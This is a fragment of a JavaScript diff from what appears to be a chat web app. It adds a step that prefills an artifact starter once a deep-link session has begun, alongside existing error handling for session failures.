+      // starter is `_prefillArtifactStarter`'s own decision, issue #2983.)
+      .then((sessionId) => { if (_artifactId && sessionId) _prefillArtifactStarter(_artifactId, _foldCommentId, sessionId, _composerGenAtStart); })
       .catch((err) => {
         console.error("chat: could not start a session for this deep link", err);
         if (!handleExpiredSession(err) && window.appToast) {
